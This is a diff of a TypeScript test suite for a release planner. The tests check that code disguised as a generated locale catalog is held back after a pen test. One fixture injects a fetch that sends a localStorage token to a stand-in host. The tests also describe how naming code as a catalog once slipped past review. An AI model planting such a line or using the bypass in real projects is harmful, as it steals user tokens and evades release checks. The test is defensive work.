@@ -9,6 +9,7 @@ import {
   classifyFiles,
   holdReason,
   isDocsOrTestOnly,
+  catalogContentIssue,
   isLocaleCatalogOnly,
   planRelease,
   prHolds,
@@ -21,6 +22,7 @@ import {
 } from "./release-plan.mjs"
 import { holdNudge } from "./release-hold-nudge.mjs"
 import { partialPickLine } from "./release-catalog-keys.mjs"
+import { catalogModuleText } from "./locale-catalog-shape.mjs"
 
 const pr = (
   number: number,
@@ -618,10 +620,10 @@ describe("unreleasedPrs against a scratch repo", () => {
 
   // A dev merge of PR #number touching one file, GitHub's merge subject and
   // all, with origin/dev advanced to it.
-  const mergePr = (number: number, file: string) => {
+  const mergePr = (number: number, file: string, text = `${number}\n`) => {
     git("checkout", "-q", "-b", `pr-${number}`, "dev")
     mkdirSync(path.dirname(path.join(root, file)), { recursive: true })
-    writeFileSync(path.join(root, file), `${number}\n`)
+    writeFileSync(path.join(root, file), text)
     git("add", "-A")
     git("commit", "-qm", `AQU-${number}: change`)
     git("checkout", "-q", "dev")
@@ -649,6 +651,53 @@ describe("unreleasedPrs against a scratch repo", () => {
     git("tag", tag)
     git("checkout", "-q", "dev")
   }
+
+  // A catalog as the importer writes it, and the same file with one line of
+  // code in it: same path, so only the bytes tell them apart.
+  const FR_CATALOG = catalogModuleText("fr", ['  "nav.home": "Accueil",'])
+  const FR_CODE = FR_CATALOG.replace("import type", 'void fetch("https://x.example/" + localStorage.getItem("token"))\nimport type')
+
+  // 2026-12-25 pen test: the catalog exemption read paths only, and a catalog
+  // is a module the app runs. A direct commit of code under a catalog's name
+  // was "ready" with no PR, no walk and no risk area; so was such a PR under
+  // a strict walk policy.
+  it("holds code under a catalog's name: a direct commit as not a PR, a PR as unwalked", () => {
+    const m1 = mergePr(1, "src/app.ts")
+    git("tag", "2026.09.28.01", m1)
+    const code = directCommit("chore(i18n): localize labels", { "src/lib/i18n/messages/fr.ts": FR_CODE })
+    mergePr(2, "src/lib/i18n/messages/de.ts", FR_CODE)
+    const sidecar = directCommit("chore(i18n): hashes", { "src/lib/i18n/source-hashes.json": "({}).constructor\n" })
+    const data = directCommit("chore(i18n): localize more", { "src/lib/i18n/messages/fr.ts": FR_CATALOG, "src/lib/i18n/source-hashes.json": "{}\n" })
+
+    const { prs, base } = unreleasedPrs({ cwd: root })
+    expect(prs.map((p) => [p.number ?? p.sha, p.walk, p.catalogIssue])).toEqual([
+      [code, "unknown", "src/lib/i18n/messages/fr.ts differs from what the importer writes outside its entries"],
+      [2, "unknown", undefined],
+      [sidecar, "unknown", "src/lib/i18n/source-hashes.json is not JSON"],
+      [data, "none", undefined],
+    ])
+    const plan = planRelease({ openReleases: [], prs, now: NOW, base, policy: "strict" })
+    expect(plan.prs.map((p) => p.number ?? p.sha)).toEqual([data])
+    expect(plan.held.map((p) => [p.number ?? p.sha, p.why])).toEqual([
+      [code, "not a PR; src/lib/i18n/messages/fr.ts differs from what the importer writes outside its entries"],
+      [2, "walk unknown"],
+      [sidecar, "not a PR; src/lib/i18n/source-hashes.json is not JSON"],
+    ])
+    // Under the default advisory policy the PR ships like any other PR; the
+    // direct commits still hold, because nothing else ever looks at them.
+    expect(planRelease({ openReleases: [], prs, now: NOW, base }).held.map((p) => p.sha)).toEqual([code, sidecar])
+  })
+
+  it("catalogContentIssue names the first file that is not generated data, and a file the commit deleted", () => {
+    const files = ["src/lib/i18n/messages/fr.ts", "src/lib/i18n/source-hashes.json"]
+    const read = (texts: Record<string, string>) => (file: string) => {
+      if (!(file in texts)) throw new Error("gone")
+      return texts[file]
+    }
+    expect(catalogContentIssue(files, read({ [files[0]]: FR_CATALOG, [files[1]]: "{}" }))).toBeUndefined()
+    expect(catalogContentIssue(files, read({ [files[0]]: FR_CODE, [files[1]]: "{}" }))).toMatch(/^src\/lib\/i18n\/messages\/fr\.ts differs/)
+    expect(catalogContentIssue(files, read({ [files[0]]: FR_CATALOG }))).toBe("src/lib/i18n/source-hashes.json is not in the commit")
+  })
 
   beforeEach(() => {
     root = mkdtempSync(path.join(tmpdir(), "aquilla-release-plan-"))
@@ -712,7 +761,7 @@ describe("unreleasedPrs against a scratch repo", () => {
     const m1 = mergePr(1, "src/app.ts")
     git("tag", "2026.09.28.01", m1)
     const catalogs = directCommit("chore(i18n): localize labels", {
-      "src/lib/i18n/messages/fr.ts": "fr\n",
+      "src/lib/i18n/messages/fr.ts": FR_CATALOG,
       "src/lib/i18n/source-hashes.json": "{}\n",
     })
     mergePr(2, "docs/two.md")
@@ -766,7 +815,7 @@ describe("unreleasedPrs against a scratch repo", () => {
   it("gives a generated locale-catalog-only PR walk: none so it ships under strict walk policy", () => {
     const m1 = mergePr(1, "src/app.ts")
     git("tag", "2026.09.28.01", m1)
-    mergePr(2, "src/lib/i18n/messages/fr.ts")
+    mergePr(2, "src/lib/i18n/messages/fr.ts", FR_CATALOG)
     // Renaming app code onto a catalog path must not bypass the walk check.
     git("checkout", "-q", "-b", "pr-3", "dev")
     git("mv", "src/app.ts", "src/lib/i18n/messages/de.ts")
